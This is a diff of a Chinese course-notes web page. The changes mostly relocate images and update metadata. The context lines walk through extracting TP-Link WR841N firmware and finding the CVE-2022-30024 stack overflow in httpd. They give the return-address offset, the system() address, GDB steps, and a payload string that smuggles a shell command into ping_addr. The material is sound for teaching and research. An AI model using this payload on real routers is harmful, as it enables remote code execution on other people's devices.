@@ -44,8 +44,8 @@
         <div class="meta">
           <span>2026.11.16</span><span>·</span>
           <span>课程笔记</span><span>·</span>
-          <span>51 分钟</span><span>·</span>
-          <span>21434 字</span>
+          <span>52 分钟</span><span>·</span>
+          <span>21766 字</span>
         </div>
         <h1>TP-Link WR841N_D v10 固件分析&amp;栈溢出利用 · 11 月 16 日</h1>
         <p class="dek">提取 .bin 文件内容、提取文件分析、IDA 反汇编 httpd 文件、栈溢出分析 等 7 个题目</p>
@@ -63,7 +63,7 @@
 <p class="code-line"><code>.bin文件分析</code></p>
 <p>用 binwalk 看基本信息：</p>
 <pre data-lang="bash"><code>binwalk "wr841nv10_wr841ndv10_en_3_16_9_up_boot(150310).bin"</code></pre>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794738354793-e0765d12-2cb6-4f50-a004-b1b058fa450d.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794738354793-e0765d12-2cb6-4f50-a004-b1b058fa450d.png" alt="binwalk 输出" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/001-b1154ecd1c.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/001-b1154ecd1c.png" alt="binwalk 输出" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>注意到这里有内容被压缩了，压缩方式是 <strong>LZMA</strong>。</p>
 <p>关于 LZMA：</p>
 <blockquote><p>LZMA（Lempel-Ziv-Markov chain-Algorithm）是由 Igor Pavlov 开发并于 2001 年首次应用于 7-Zip 的无损压缩算法，基于 LZ77 和 Deflate 算法改进。该算法采用字典编码机制，支持最大 4GB 可变字典，结合区间编码及 BCJ/BCJ2 跳转地址压缩技术，其压缩率通常高于 bzip2。<br><br>内容来自百度百科：https://baike.baidu.com/item/LZMA/10542921</p></blockquote>
@@ -75,23 +75,23 @@
 <pre data-lang="bash"><code>binwalk -eM "wr841nv10_wr841ndv10_en_3_16_9_up_boot(150310).bin"</code></pre>
 <p><strong>参数分析：</strong></p>
 <table><thead><tr><th>参数</th><th>作用</th></tr></thead><tbody><tr><td><code>-e</code> / <code>--extract</code></td><td>把扫描到的每一段内容<strong>自动提取</strong>出来，存到一个 <code>_&lt;文件名&gt;.extracted/</code> 目录里</td></tr><tr><td><code>-M</code> / <code>--matryoshka</code></td><td>提取出来的东西<strong>再递归扫描一遍</strong>（像套娃），比如从固件里切出一个 LZMA 块，再自动把它解压</td></tr></tbody></table>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794739487886-c84aac20-0a40-46e1-a087-67f5e091ef39.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794739487886-c84aac20-0a40-46e1-a087-67f5e091ef39.png" alt="提取结果" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/002-63e9bd452c.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/002-63e9bd452c.png" alt="提取结果" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <hr>
 <h3 id="s2">提取文件分析</h3>
 <p><strong>产物分析：</strong></p>
 <table><thead><tr><th>文件</th><th>来源</th><th>是什么</th></tr></thead><tbody><tr><td><code>120200.squashfs</code></td><td>偏移 <code>0x120200</code> 切出</td><td><strong>完整根文件系统</strong>，SquashFS v4 + LZMA，2.47 MB</td></tr><tr><td><code>20400</code></td><td>偏移 <code>0x20400</code> 切出</td><td>Linux 内核的 LZMA 压缩块（uImage 的数据部分）</td></tr><tr><td><code>20400.7z</code></td><td>上一步的产物</td><td>binwalk 调 7z 把 LZMA 解开后的<strong>内核镜像</strong>（uImage/vmlinux 内容）</td></tr><tr><td><code>3A10</code></td><td>偏移 <code>0x3A10</code> 切出</td><td><strong>U-Boot 的 LZMA 压缩块</strong>（<code>0x3A10</code> 是 uImage 数据起点）</td></tr><tr><td><code>3A10.7z</code></td><td>上一步产物</td><td>解压后的 <strong>U-Boot bootloader</strong>（<code>U-Boot 1.1.4 Mar 10 2015</code>）</td></tr><tr><td><code>squashfs-root/</code></td><td>由 <code>120200.squashfs</code> 解出</td><td><strong>路由器根文件系统目录</strong>——固件的全部用户态都在这里</td></tr><tr><td><code>squashfs-root-0/</code></td><td>同上，可能是第二次解包产物</td><td>和 <code>squashfs-root</code> 内容基本重复（<code>-0</code> 是 binwalk 给重名目录加的后缀）</td></tr></tbody></table>
 <p>所以我们接下来要分析的文件在 <code>squashfs-root/</code> 文件夹中。</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794739826607-47a8e3a7-6fc4-4821-a5cb-153ac44b02f9.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794739826607-47a8e3a7-6fc4-4821-a5cb-153ac44b02f9.png" alt="squashfs-root 目录" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/003-9dae5cd58b.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/003-9dae5cd58b.png" alt="squashfs-root 目录" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p><strong>完整结构：</strong></p>
 <table><thead><tr><th>目录</th><th>内容</th><th>安全/分析价值</th></tr></thead><tbody><tr><td><code>bin/busybox</code> + 一大堆软链接（<code>sh</code>、<code>ls</code>、<code>cat</code>…）</td><td>所有基础命令</td><td>busybox 版本、有没有 shellshock 类问题</td></tr><tr><td><code>sbin/</code> 里的 <code>hostapd</code>、<code>wpa_supplicant</code>、<code>iwconfig</code>/<code>iwpriv</code>/<code>wlanconfig</code>、<code>iptables-multi</code>、<code>tc</code>、<code>pppd</code>、<code>xl2tpd</code></td><td>无线/防火墙/NAT/VPN 主程序</td><td><strong>WPS、hostapd 漏洞、iptables 命令注入</strong>常在这里</td></tr><tr><td><code>usr/sbin/dropbearmulti</code></td><td>SSH 服务端 + 客户端合一</td><td>默认 SSH 是否开启、密钥生成逻辑</td></tr><tr><td><code>usr/bin/httpd</code></td><td><strong>TP-Link 的 Web 服务器</strong>（不是 busybox httpd，是 TP-Link 自己写的）</td><td>Web 登录、加密、配置上传的入口，CVE 重灾区</td></tr><tr><td><code>web/</code></td><td>Web 管理界面全部资源（<code>userRpm/*.htm</code>、<code>help/*</code>、<code>login/encrypt.js</code>、<code>dynaform/</code>、<code>oem/model.conf</code>）</td><td><strong>前端加密逻辑、登录、命令注入点、密码回显</strong>，做审计从这里入手</td></tr><tr><td><code>lib/</code></td><td>uClibc 0.9.30 + <code>libwpa_*</code> + <code>libiptc</code>、<code>libxtables</code> 等</td><td>判断 libc 版本，找 uClibc 已知问题</td></tr><tr><td><code>lib/modules/2.6.31/</code></td><td>内核模块：<code>ath_dev.ko</code>、<code>ath_hal.ko</code>、<code>umac.ko</code>、<code>art-honeybee-2.0.ko</code>、<code>nf_*.ko</code>、<code>xt_*.ko</code>、<code>ipt_*.ko</code></td><td><strong>Atheros 无线驱动 + netfilter</strong>，说明 SoC 是 Atheros（AR9341 一类）、内核 2.6.31</td></tr><tr><td><code>etc/</code></td><td><code>passwd -&gt; ../tmp/passwd</code>（<strong>软链到 /tmp</strong>）、<code>shadow</code>、<code>rc.d/rcS</code>、<code>rc.modules</code>、<code>rc.wlan</code>、<code>ath/default_wsc_cfg.txt</code>、<code>wpa2/hostapd.eap_user</code>、<code>inittab</code>、<code>securetty</code></td><td><strong>启动流程、默认口令、WPS 配置</strong></td></tr><tr><td><code>etc/passwd -&gt; ../tmp/passwd</code></td><td>注意！</td><td>固件里 <strong>passwd 是软链接到 /tmp</strong>，开机时由 init 脚本用内置默认值生成（<code>admin:admin</code> 或 <code>root:…</code> 之类）——想去掉口令保护改固件时这是关键点</td></tr><tr><td><code>dev/</code>、<code>proc/</code>、<code>sys/</code>、<code>tmp/</code>、<code>var/</code>、<code>mnt/</code>、<code>root/</code></td><td>运行时挂载点（空目录）</td><td>结构参考</td></tr><tr><td><code>etc/wr941n.ico</code></td><td>图标</td><td>顺带说明这个固件和 WR941N 共享部分资源（同一套 TP-Link 固件框架）</td></tr></tbody></table>
 <p>所以下一步就是分析 <code>usr/bin/httpd</code> 中的内容。</p>
 <p>放入 IDA 就能反汇编了：</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794740287563-24371467-6eba-4da4-b38d-4c841cec87ad.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794740287563-24371467-6eba-4da4-b38d-4c841cec87ad.png" alt="IDA 打开 httpd" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/004-8314fca6e6.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/004-8314fca6e6.png" alt="IDA 打开 httpd" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <hr>
 <h3 id="s3">IDA 反汇编 httpd 文件</h3>
 <p>栈溢出发生的函数是 <code>ipAddrDispose</code>，对应的 CVE 是 <strong>CVE-2022-30024</strong>。</p>
 <p>相关技术博客：https://www.anquanke.com/post/id/282931#h2-6</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794753463013-bde1dd8f-bde6-43bf-8726-3bfc1015d2ee.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794753463013-bde1dd8f-bde6-43bf-8726-3bfc1015d2ee.png" alt="IDA 反汇编" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/005-491da349b5.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/005-491da349b5.png" alt="IDA 反汇编" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p><strong>栈溢出部分伪代码：</strong></p>
 <pre data-lang="c"><code>int ipAddrDispose(char *ping_addr)
 {
@@ -168,16 +168,16 @@
 <pre data-lang="bash"><code>ping &lt;ping_addr&gt;</code></pre>
 <p>如果 <code>ping_addr</code> 里带空格，就可能被注入额外参数。这个函数原本是想把空格过滤掉，防止命令注入；结果它自己的临时缓冲区只有 51 字节，又没有检查长度，反而成了栈溢出点。</p>
 <p><code>ipAddrDispose</code> 相关反汇编（图片由 AI 生成）：</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794816745544-2cea6e88-deb1-4914-9c57-70907d643e85.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794816745544-2cea6e88-deb1-4914-9c57-70907d643e85.png" alt="ipAddrDispose 反汇编" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/006-e0b99bf8ab.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/006-e0b99bf8ab.png" alt="ipAddrDispose 反汇编" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p><strong>相对 <code>buf</code> 起点的偏移：</strong></p>
 <table><thead><tr><th>相对 buf 偏移</th><th>内容</th><th>说明</th></tr></thead><tbody><tr><td>0</td><td><code>buf[0]</code></td><td><code>sp+0x34</code></td></tr><tr><td>0..50</td><td><code>buf[51]</code></td><td>正常范围</td></tr><tr><td>160</td><td>saved <code>$s0</code></td><td><code>sp+0xD4</code></td></tr><tr><td>164</td><td>saved <code>$s1</code></td><td><code>sp+0xD8</code></td></tr><tr><td><strong>168</strong></td><td>saved <code>$ra</code></td><td><code>sp+0xDC</code></td></tr><tr><td>172</td><td>调用者 <code>sp</code></td><td><code>sp+0xE0 - 0x34 = buf+0xAC</code></td></tr></tbody></table>
 <p>因此覆盖 <code>$ra</code> 的偏移是 <strong>168 字节</strong>，同时可以控制 <code>$s0</code>（160）和 <code>$s1</code>（164）。</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794816951868-73f5d3dd-0505-48d8-99da-ab1d52a7b664.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794816951868-73f5d3dd-0505-48d8-99da-ab1d52a7b664.png" alt="覆盖布局" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/007-881e8f822a.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/007-881e8f822a.png" alt="覆盖布局" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>接下来需要寻找输入点，从伪代码看，栈溢出的部分接收的就是 <code>ping_addr</code> 的值，从函数可以看出来这个 <code>ping_addr</code> 也是从其他地方传进来的。</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794755005030-d4e19b4e-59bb-4350-a7d9-745c58fdd73a.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794755005030-d4e19b4e-59bb-4350-a7d9-745c58fdd73a.png" alt="调用链" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/008-67d6c01ce1.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/008-67d6c01ce1.png" alt="调用链" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>这里有两种方法找到对应的函数，一种是直接交叉索引，一种是字符串搜索。</p>
 <p>交叉索引直接对着函数名按 <code>x</code> 即可，双击当前选择的位置即可进入对应函数。</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794790227191-20d0decc-6045-472d-a882-61c5cf3fe32e.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794790227191-20d0decc-6045-472d-a882-61c5cf3fe32e.png" alt="交叉索引" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/009-94f4d5d280.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/009-94f4d5d280.png" alt="交叉索引" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p><strong>字符串搜索的过程如下：</strong></p>
 <pre data-lang=""><code>httpGetEnv(conn, "ping_addr")      ; 0x44A5C8，返回 char*
         |
@@ -190,21 +190,21 @@
         v
 ipAddrDispose(char *ping_addr)     ; 0x46D000，$a0 就是刚才那个指针</code></pre>
 <p>可以从字符串找 <code>"ping_addr"</code>：</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789079809-876766e7-4786-4441-b947-bc6094dbfdf9.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789079809-876766e7-4786-4441-b947-bc6094dbfdf9.png" alt="字符串搜索" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/010-b9cb69042f.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/010-b9cb69042f.png" alt="字符串搜索" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>双击 <code>sub_44A530</code> 到对应函数：</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789096821-0bdee53a-f886-42d9-af79-0b3162091c6c.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789096821-0bdee53a-f886-42d9-af79-0b3162091c6c.png" alt="sub_44A530" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/011-6a44163d85.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/011-6a44163d85.png" alt="sub_44A530" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>进入伪代码：</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789157731-a9042084-f6ec-4227-abf7-02e022752f75.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789157731-a9042084-f6ec-4227-abf7-02e022752f75.png" alt="伪代码" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/012-3557aaf939.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/012-3557aaf939.png" alt="伪代码" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>因为在解压出的 htm 源代码中（位置：<code>squashfs-root/web/userRpm/DiagnosticRpm.htm</code>）：</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789474673-02eb36e8-5d06-47b9-a12d-79c83f6c0878.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789474673-02eb36e8-5d06-47b9-a12d-79c83f6c0878.png" alt="DiagnosticRpm.htm" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/013-9e79f3a867.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/013-9e79f3a867.png" alt="DiagnosticRpm.htm" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>（<code>squashfs-root/web/userRpm/PingIframeRpm.htm</code>）</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789657968-8d460286-9bea-443d-9e99-d0f50499a9ba.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789657968-8d460286-9bea-443d-9e99-d0f50499a9ba.png" alt="PingIframeRpm.htm" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/014-4ae0d5cc81.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/014-4ae0d5cc81.png" alt="PingIframeRpm.htm" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>浏览器发出的 URL 里就是 <code>?ping_addr=...</code>；服务端必须用同样的字符串去取，所以 httpd 的代码里才会有字符串 <code>"ping_addr"</code>。</p>
 <p>而我们 IDA 打开的 <code>sub_44A530</code> 就是 <code>/userRpm/PingIframeRpm.htm</code> 的处理函数：</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789970599-261d6832-b203-439c-99ca-67d30dbed45c.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789970599-261d6832-b203-439c-99ca-67d30dbed45c.png" alt="处理函数" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789901997-2f88dce5-bd5d-4749-a5bc-1510bf267f68.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794789901997-2f88dce5-bd5d-4749-a5bc-1510bf267f68.png" alt="参数对应" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/015-70a275f28c.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/015-70a275f28c.png" alt="处理函数" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/016-8c6f3efce1.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/016-8c6f3efce1.png" alt="参数对应" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>参数名也能一一对应，这里也能看到调用了 <code>ipAddrDispose</code>：</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794790066224-2da208de-1e9d-4ac5-bcdc-eb1ff30e0e19.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794790066224-2da208de-1e9d-4ac5-bcdc-eb1ff30e0e19.png" alt="调用 ipAddrDispose" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/017-11e86d6b46.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/017-11e86d6b46.png" alt="调用 ipAddrDispose" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p><strong>关键部分伪代码：</strong></p>
 <pre data-lang="c"><code>ping_addr = httpGetEnv(conn, "ping_addr");
 do_type   = httpGetEnv(conn, "doType");
@@ -225,14 +225,14 @@ if (!strcmp(is_new, "new")) {
 <p>system 不在 httpd 里，需要加载 <code>libuClibc-0.9.30.so</code>。</p>
 <p>用 nm 寻找 <code>cmd</code> 的偏移：</p>
 <pre data-lang="bash"><code>nm -D --defined-only libuClibc-0.9.30.so | grep -w system</code></pre>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794811609558-77012e07-9597-4aa1-8345-efa52164ef82.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794811609558-77012e07-9597-4aa1-8345-efa52164ef82.png" alt="nm 结果" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/018-9f660ddbf8.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/018-9f660ddbf8.png" alt="nm 结果" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p><code>0x50150</code> 就是 system 在 libc 里的偏移。</p>
 <p>所以：</p>
 <pre data-lang=""><code>运行时地址 = libc 基址 + 0x50150</code></pre>
 <hr>
 <h3 id="s5">环境搭建 &amp; 调试</h3>
 <p>用 <code>file</code> 指令看 httpd 文件的属性：</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794792173835-a1ccfc39-a3a5-4607-bb72-a354870f49fb.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794792173835-a1ccfc39-a3a5-4607-bb72-a354870f49fb.png" alt="file httpd" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/019-e8d3c82d94.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/019-e8d3c82d94.png" alt="file httpd" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p><strong>重要的信息有以下几点：</strong></p>
 <table><thead><tr><th>字段</th><th>含义</th><th>对调试的影响</th></tr></thead><tbody><tr><td><code>ELF 32-bit</code></td><td>32 位 ELF</td><td>pwntools 用 <code>p32()</code>，<code>context.bits=32</code></td></tr><tr><td><strong><code>MSB</code></strong></td><td><strong>Most Significant Byte = 大端</strong></td><td>必须 <code>qemu-mips-static</code>，<strong>不是</strong> <code>qemu-mipsel-static</code>；pwntools 必须 <code>endian='big'</code></td></tr><tr><td><code>MIPS, MIPS32 rel2</code></td><td>MIPS32 Release 2 指令集</td><td>QEMU 的 MIPS 模拟器支持，GDB 用 <code>set architecture mips</code></td></tr><tr><td><code>dynamically linked</code></td><td><strong>动态链接</strong></td><td>不能单独拷一个 httpd 就跑，必须配套提供 <code>/lib/ld-uClibc.so.0</code> 和依赖库</td></tr></tbody></table>
 <p><strong>MIPS 是什么？</strong></p>
@@ -338,7 +338,7 @@ sudo chmod +x rootfs_rw/qemu-mips-static</code></pre>
 # $1 = 0x41414141
 (gdb)</code></pre>
 <p>关键结果截图：</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794807758346-484b18ea-24ca-4329-962a-631f1d7318bf.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794807758346-484b18ea-24ca-4329-962a-631f1d7318bf.png" alt="关键结果" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/020-2d43d380f6.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/020-2d43d380f6.png" alt="关键结果" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p><strong>GDB 指令解释：</strong></p>
 <table><thead><tr><th>命令</th><th>作用</th></tr></thead><tbody><tr><td><code>set $sp = 0x40800030</code></td><td>把栈指针设回 <code>ipAddrDispose</code> 的<strong>帧基址</strong>。函数帧是 <code>0xE0</code>，saved 寄存器就在 <code>sp+0xD4/0xD8/0xDC</code></td></tr><tr><td><code>set $pc = 0x46d300</code></td><td>把 PC 设到 <strong>epilogue 第一条指令</strong>，跳过后面的 <code>strcpy</code>/解析/DNS，直接去恢复寄存器</td></tr><tr><td><code>x/4i $pc</code></td><td>从 <code>$pc</code> 开始反汇编 4 条指令，确认停在对的地方</td></tr><tr><td><code>si</code></td><td>stepi：<strong>执行一条机器指令</strong></td></tr><tr><td><code>p/x $ra</code></td><td>以十六进制打印 <code>$ra</code> 寄存器</td></tr></tbody></table>
 <p><strong>四条 MIPS 指令：</strong></p>
@@ -574,7 +574,7 @@ if __name__ == "__main__":
     sys.exit(main())</code></pre>
 <p><strong>生成的 payload.txt 内容：</strong></p>
 <pre data-lang=""><code>AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA*³!PAAAA*¯ÀAAAAAAAAAAAAAAAAAAAAAAAAls${IFS}/tmp&gt;/tmp/ls.txt;#</code></pre>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794816998425-1745b791-6af7-4ab9-aa3f-e89f8022f3d7.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1794816998425-1745b791-6af7-4ab9-aa3f-e89f8022f3d7.png" alt="payload 内容" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/021-1ba62416cd.png" title="点击看大图"><img src="../assets/images/产业班课程笔记--逆向与二进制--TP-Link-WR841N_D-v10-固件分析-栈溢出利用/021-1ba62416cd.png" alt="payload 内容" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>接下来用 <code>ls.cmd</code> 配合 GDB 进行 RCE。</p>
 <p><strong>ls.cmd 内容：</strong></p>
 <pre data-lang="bash"><code># GDB direct-call proof for CVE-2022-30024, libc-base independent.
@@ -769,7 +769,7 @@ pipe_mud80
 wr841n
 (gdb)</code></pre>
